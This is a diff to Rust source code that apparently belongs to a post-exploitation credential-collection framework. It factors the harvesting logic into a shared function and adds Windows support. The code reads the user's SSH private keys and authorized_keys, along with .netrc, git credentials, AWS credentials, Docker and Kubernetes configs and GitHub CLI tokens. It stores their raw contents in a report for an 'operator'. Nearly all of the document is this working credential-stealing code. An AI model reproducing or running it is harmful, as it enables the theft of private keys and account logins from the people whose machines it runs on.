@@ -229,6 +229,105 @@ pub fn collect(mode: &str, raw: bool, args: &Value) -> Result<Collected, String>
     Ok(out)
 }
 
+/// The credential files of the user, wherever the platform keeps them.
+///
+/// SSH keys, the authorised keys, and the plain-text password files of
+/// the tools the user has logged into exist on every desktop the
+/// framework runs on; only the home directory differs.  The reading is
+/// written once here, and each platform hands it its home: the platform
+/// parts below add only what is theirs (the Kerberos caches and the
+/// shadow file on unix, the AppData spelling of the github hosts on
+/// Windows).
+fn collect_local_files(out: &mut Collected, home: &std::path::Path, user: &str) {
+    let ssh_dir = home.join(".ssh");
+    // The SSH private keys.
+    for name in ["id_rsa", "id_ecdsa", "id_ed25519", "id_dsa"] {
+        let path = ssh_dir.join(name);
+        if let Ok(bytes) = std::fs::read(&path) {
+            if bytes.starts_with(b"-----BEGIN") {
+                out.entries.push(
+                    Credential::new(KIND_KEY, "ssh")
+                        .with_account(user)
+                        .with_target(&path.display().to_string())
+                        .with_confidence(95)
+                        .with_note("a private key of the user")
+                        .with_bytes(&bytes),
+                );
+            }
+        }
+    }
+    // The public keys are not secrets, but they say who the host talks
+    // to, so the operator gets them in the report.
+    let authorized = ssh_dir.join("authorized_keys");
+    if let Ok(text) = std::fs::read_to_string(&authorized) {
+        for line in text.lines().take(20) {
+            let line = line.trim();
+            if line.is_empty() || line.starts_with('#') {
+                continue;
+            }
+            let parts: Vec<&str> = line.split_whitespace().collect();
+            if parts.len() >= 2 {
+                out.entries.push(
+                    Credential::new(KIND_KEY, "ssh")
+                        .with_account(parts[1])
+                        .with_target(&authorized.display().to_string())
+                        .with_confidence(60)
+                        .with_note("an authorised public key")
+                        .with_secret(parts[1]),
+                );
+            }
+        }
+    }
+
+    // The plain text password files.
+    for (path, kind, note) in [
+        (
+            home.join(".netrc"),
+            KIND_PASSWORD,
+            "the login file of the user",
+        ),
+        (
+            home.join(".git-credentials"),
+            KIND_PASSWORD,
+            "the git credentials",
+        ),
+        (
+            home.join(".aws").join("credentials"),
+            KIND_KEY,
+            "the cloud credentials",
+        ),
+        (
+            home.join(".docker").join("config.json"),
+            KIND_TOKEN,
+            "the container registry login",
+        ),
+        (
+            home.join(".kube").join("config"),
+            KIND_TOKEN,
+            "the kubernetes configuration",
+        ),
+        (
+            home.join(".config").join("gh").join("hosts.yml"),
+            KIND_TOKEN,
+            "the github login",
+        ),
+    ] {
+        if let Ok(bytes) = std::fs::read(&path) {
+            if bytes.is_empty() {
+                continue;
+            }
+            out.entries.push(
+                Credential::new(kind, "file")
+                    .with_account(user)
+                    .with_target(&path.display().to_string())
+                    .with_confidence(70)
+                    .with_note(note)
+                    .with_bytes(&bytes),
+            );
+        }
+    }
+}
+
 /// The platform part of the collection.
 #[cfg(windows)]
 mod platform {
@@ -276,7 +375,53 @@ mod platform {
         Ok(())
     }
 
-    pub fn local(_out: &mut Collected) {}
+    /// The credential files of the user.
+    ///
+    /// The same files a unix operator reads exist on a Windows profile:
+    /// the SSH keys in .ssh, the cloud and container logins, the git
+    /// credentials.  Only the home directory differs, so the reading is
+    /// the shared one; what Windows adds is its own spelling of home and
+    /// the place the GitHub CLI keeps its hosts (AppData).
+    pub fn local(out: &mut Collected) {
+        let home = ["USERPROFILE", "HOME"]
+            .iter()
+            .find_map(|var| std::env::var(var).ok().filter(|v| !v.is_empty()))
+            .or_else(|| {
+                let drive = std::env::var("HOMEDRIVE").unwrap_or_default();
+                let path = std::env::var("HOMEPATH").unwrap_or_default();
+                if drive.is_empty() || path.is_empty() {
+                    None
+                } else {
+                    Some(format!("{drive}{path}"))
+                }
+            });
+        let home = match home {
+            Some(h) => h,
+            None => return,
+        };
+        let user = std::env::var("USERNAME").unwrap_or_else(|_| "user".to_string());
+        collect_local_files(out, std::path::Path::new(&home), &user);
+
+        // The GitHub CLI keeps its hosts under AppData on Windows, not
+        // under .config like everywhere else.
+        if let Ok(appdata) = std::env::var("APPDATA") {
+            if !appdata.is_empty() {
+                let path = std::path::Path::new(&appdata).join("GitHub CLI").join("hosts.yml");
+                if let Ok(bytes) = std::fs::read(&path) {
+                    if !bytes.is_empty() {
+                        out.entries.push(
+                            Credential::new(KIND_TOKEN, "file")
+                                .with_account(&user)
+                                .with_target(&path.display().to_string())
+                                .with_confidence(70)
+                                .with_note("the github login")
+                                .with_bytes(&bytes),
+                        );
+                    }
+                }
+            }
+        }
+    }
 }
 
 #[cfg(not(windows))]
@@ -315,44 +460,7 @@ mod platform {
             _ => return,
         };
         let user = std::env::var("USER").unwrap_or_else(|_| "user".to_string());
-
-        // The SSH private keys.
-        for name in ["id_rsa", "id_ecdsa", "id_ed25519", "id_dsa"] {
-            let path = format!("{home}/.ssh/{name}");
-            if let Ok(bytes) = std::fs::read(&path) {
-                if bytes.starts_with(b"-----BEGIN") {
-                    out.entries.push(
-                        Credential::new(KIND_KEY, "ssh")
-                            .with_account(&user)
-                            .with_target(&path)
-                            .with_confidence(95)
-                            .with_note("a private key of the user")
-                            .with_bytes(&bytes),
-                    );
-                }
-            }
-        }
-        // The public keys are not secrets, but they say who the host talks
-        // to, so the operator gets them in the report.
-        if let Ok(text) = std::fs::read_to_string(format!("{home}/.ssh/authorized_keys")) {
-            for line in text.lines().take(20) {
-                let line = line.trim();
-                if line.is_empty() || line.starts_with('#') {
-                    continue;
-                }
-                let parts: Vec<&str> = line.split_whitespace().collect();
-                if parts.len() >= 2 {
-                    out.entries.push(
-                        Credential::new(KIND_KEY, "ssh")
-                            .with_account(parts[1])
-                            .with_target(&format!("{home}/.ssh/authorized_keys"))
-                            .with_confidence(60)
-                            .with_note("an authorised public key")
-                            .with_secret(parts[1]),
-                    );
-                }
-            }
-        }
+        collect_local_files(out, std::path::Path::new(&home), &user);
 
         // The Kerberos cache: the ticket of the user is a session ticket.
         let cache_dir = match std::fs::read_dir("/tmp") {
@@ -377,54 +485,6 @@ mod platform {
                         .with_target(&path)
                         .with_confidence(85)
                         .with_note("the credential cache of the user")
-                        .with_bytes(&bytes),
-                );
-            }
-        }
-
-        // The plain text password files.
-        for (path, kind, note) in [
-            (
-                format!("{home}/.netrc"),
-                KIND_PASSWORD,
-                "the login file of the user",
-            ),
-            (
-                format!("{home}/.git-credentials"),
-                KIND_PASSWORD,
-                "the git credentials",
-            ),
-            (
-                format!("{home}/.aws/credentials"),
-                KIND_KEY,
-                "the cloud credentials",
-            ),
-            (
-                format!("{home}/.docker/config.json"),
-                KIND_TOKEN,
-                "the container registry login",
-            ),
-            (
-                format!("{home}/.kube/config"),
-                KIND_TOKEN,
-                "the kubernetes configuration",
-            ),
-            (
-                format!("{home}/.config/gh/hosts.yml"),
-                KIND_TOKEN,
-                "the github login",
-            ),
-        ] {
-            if let Ok(bytes) = std::fs::read(&path) {
-                if bytes.is_empty() {
-                    continue;
-                }
-                out.entries.push(
-                    Credential::new(kind, "file")
-                        .with_account(&user)
-                        .with_target(&path)
-                        .with_confidence(70)
-                        .with_note(note)
                         .with_bytes(&bytes),
                 );
             }
